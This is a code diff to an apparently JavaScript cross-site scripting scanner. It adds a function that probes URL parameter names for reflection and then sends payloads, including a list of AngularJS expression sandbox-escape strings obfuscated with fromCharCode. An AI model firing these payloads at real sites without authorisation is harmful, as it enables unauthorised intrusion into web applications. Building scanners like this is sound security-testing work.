@@ -111,6 +111,53 @@ export async function scanParams(baseUrl, params, { limit = 5, onResponse } = {}
   return findings;
 }
 
+const NAME_EXPRESSION_PAYLOADS = [
+  'alert(1)',
+  "$on.constructor('alert(1)')()",
+  '$on.constructor(String.fromCharCode(97,108,101,114,116,40,49,41))()',
+  'toString().constructor.prototype.charAt=[].join;[1]|orderBy:toString().constructor.fromCharCode(120,61,49,125,32,125,32,125,59,97,108,101,114,116,40,49,41,47,47)',
+];
+
+function buildNameUrl(baseUrl, triggerParam, name, value = 'x') {
+  const u = new URL(baseUrl);
+  if (triggerParam && !u.searchParams.has(triggerParam)) u.searchParams.set(triggerParam, '1');
+  u.searchParams.append(name, value);
+  return u.toString();
+}
+
+export async function scanParamNames(baseUrl, params, { limit = 3, maxNames = 10, onResponse } = {}) {
+  const findings = [];
+  const jobs = params.slice(0, maxNames);
+  let next = 0;
+  async function worker() {
+    while (next < jobs.length) {
+      const trigger = jobs[next++];
+      const marker = `xkm${Math.random().toString(36).slice(2)}`;
+      const probe = await request(buildNameUrl(baseUrl, trigger, marker));
+      if (!probe.ok) continue;
+      onResponse?.(probe.body);
+      const idx = probe.body.indexOf(marker);
+      if (idx === -1) continue;
+      const context = detectContext(probe.body, idx);
+      const payloads = [...payloadsFor(context), ...NAME_EXPRESSION_PAYLOADS];
+      let matched = 0;
+      for (const payload of payloads) {
+        if (matched >= 3) break;
+        const url = buildNameUrl(baseUrl, trigger, payload);
+        const res = await request(url);
+        if (!res.ok) continue;
+        onResponse?.(res.body);
+        if (isRawReflection(res.body, payload)) {
+          findings.push({ param: payload, triggerParam: trigger, viaName: true, context, vulnerable: true, url });
+          matched++;
+        }
+      }
+    }
+  }
+  await Promise.all(Array.from({ length: Math.min(limit, jobs.length) }, worker));
+  return findings;
+}
+
 export async function scanPostForms(forms, { limit = 5, maxFieldsPerForm = 10, onResponse } = {}) {
   const postForms = forms.filter((f) => f.method === 'POST');
   const jobs = [];
